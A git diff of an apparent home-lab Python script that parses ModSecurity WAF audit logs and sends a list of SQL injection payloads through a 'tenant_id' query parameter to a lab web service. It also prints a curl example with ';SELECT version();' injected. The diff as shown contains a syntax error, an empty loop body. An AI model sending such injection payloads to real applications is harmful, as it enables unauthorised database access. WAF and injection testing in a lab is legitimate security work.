@@ -1,9 +1,42 @@
 #!/usr/bin env python3
 import os
-import time
 import requests
+import json
 from pprint import pprint
+import sys
 
+"""Notes:
+    - Use Raw Strings for Regex
+    - Use f strings for building output to console
+    - If you touch byte strings - convert to regular strings as soon as possible with .decode()
+    - Convert json strings into python objects with json.loads()
+    - Convert python objects into json strings json.dumps()
+"""
+logs = {}
+
+with open("/home/mmossman/appsec-lab/websec/waf/logs/audit.log", "r", encoding='utf-8') as log_file:
+    for line in log_file:
+        data = json.loads(line)
+        logs = {
+            data['transaction']['request']['uri'] : {
+                'status_code': data['transaction']['response']['http_code'],
+                'producer': data['transaction']['producer']['modsecurity']
+            }
+        }
+        for entry in data['transaction']['messages']:
+            
+        print(data['transaction']['request']['uri'])
+        print(data['transaction']['response']['http_code'])
+        print(data['transaction']['producer']['modsecurity'])
+        for entry in data['transaction']['messages']:
+            print(entry['message'])
+            print(entry['details']['ruleId'])
+            print(entry['details']['file'])
+            print(entry['details']['lineNumber'])
+        #print(json.dumps(data, indent=2))
+        break
+
+sys.exit()
 
 print(os.ctermid())
 payloads = [
@@ -37,16 +70,19 @@ payloads = [
         # System stats
         "select count(*) from pg_stat_activity",
         "select extname, extversion from pg_extension",
+
+        # Function calls
+        "select concat(owner, ' ', title) as owner_title FROM documents;"
         ]
 
 result_ctr = 0
 results_success = {}
 results_fail = {}
 
-for i in range(10):
+for i in range(1):
     for payload in payloads:
         query_dict = {'tenant_id': payload }
-        r = requests.get("http://compute.home.lab:5000/documents", params=query_dict)
+        r = requests.get("http://compute.home.lab:8000/documents", params=query_dict)
         if r.status_code == 200:
             results_success[result_ctr] = [ r.status_code, payload ]
             print (r.status_code)
@@ -61,6 +97,7 @@ print("Requests Sent: {}".format(result_ctr))
 print("Requests that returned 200: {}".format(len(results_success)))
 print("Requests that return not 200: {}".format(len(results_fail)))
 
+print("Send individual requests with curl http://compute.home.lab:5000/documents?tenant_id=;SELECT%20version();")
 
 #for i in range(1):
 #    for payload in payloads:
